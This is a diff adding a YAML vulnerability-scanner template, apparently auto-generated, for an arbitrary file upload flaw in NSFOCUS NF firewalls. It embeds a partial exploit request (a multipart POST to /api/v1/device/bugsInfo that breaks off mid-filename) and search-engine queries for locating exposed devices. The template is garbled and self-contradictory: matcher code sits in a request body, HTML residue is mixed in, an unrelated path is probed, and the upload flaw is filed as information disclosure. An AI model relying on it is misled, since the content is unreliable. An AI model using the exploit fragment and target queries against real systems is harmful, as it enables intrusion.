@@ -1,0 +1,126 @@
+Id:
+VulnIde: 'vuln-Tss-5004'
+Name: 'Nsfocus-NF-Firewall-FileUpload'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/mail/include/header_main.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+      Cookie: PHPSESSID_NF=82c13f359d0dd8f51c29d658a9c8ac72
+      matchers: 
+    PostData: |-
+      - type: dsl
+      dsl:
+      - "status_code_1 == 200 && contains(body_1, 'upload file success')"
+      - "status_code_2 == 200 && contains(body_2, 'upload file success')"
+      - "status_code_3 == 200 && contains(body_3, '{{randstr}}')"
+      condition: and
+      %3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Nsfocus-NF-Firewall-FileUpload
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: Nsfocus-NF-Firewall-FileUpload
+  info:
+   name: Green Alliance NF Next Generation Firewall Arbitrary File Upload Vulnerability
+   author: Zero Trust Security Attack and Defense Laboratory
+   severity: high
+   description: |
+   Green Alliance SSL VPN has an arbitrary file upload vulnerability, allowing attackers to obtain server privileges and execute remote commands by sending special request packets
+   metadata:
+   fofa-query: app="NSFOCUS-下一代防火墙"
+   hunter-query: web.title="用户认证 - NSFOCUS NF"
+  http:
+   - raw:
+   - |
+   POST /api/v1/device/bugsInfo HTTP/1.1
+   Host: {{Host}}:8081
+   Content-Type: multipart/form-data; boundary=1d52ba2a11ad8a915eddab1a0e85acd9
+   User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+   Content-Length: 238
+   Accept-Encoding: gzip, deflate
+   Connection: close
+   --1d52ba2a11ad8a915eddab1a0e85acd9
+   Content-Disposition: form-data; name="file"; filename="sess_82c13f
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-6502）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106502
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Nsfocus-NF-Firewall-FileUpload
+    Description: |
+      【语料描述】Nsfocus-NF-Firewall-FileUpload
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: Nsfocus-NF-Firewall-FileUpload
+      info:
+       name: Green Alliance NF Next Generation Firewall Arbitrary File Upload Vulnerability
+       author: Zero Trust Security Attack and Defense Laboratory
+       severity: high
+       description: |
+       Green Alliance SSL VPN has an arbitrary file upload vulnerability, allowing attackers to obtain server privileges and execute remote commands by sending special request packets
+       metadata:
+       fofa-query: app="NSFOCUS-下一代防火墙"
+       hunter-query: web.title="用户认证 - NSFOCUS NF"
+      http:
+       - raw:
+       - |
+       POST /api/v1/device/bugsInfo HTTP/1.1
+       Host: {{Host}}:8081
+       Content-Type: multipart/form-data; boundary=1d52ba2a11ad8a915eddab1a0e85acd9
+       User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+       Content-Length: 238
+       Accept-Encoding: gzip, deflate
+       Connection: close
+       --1d52ba2a11ad8a915eddab1a0e85acd9
+       Content-Disposition: form-data; name="file"; filename="sess_82c13f
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-6502）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-6502)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-6502). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
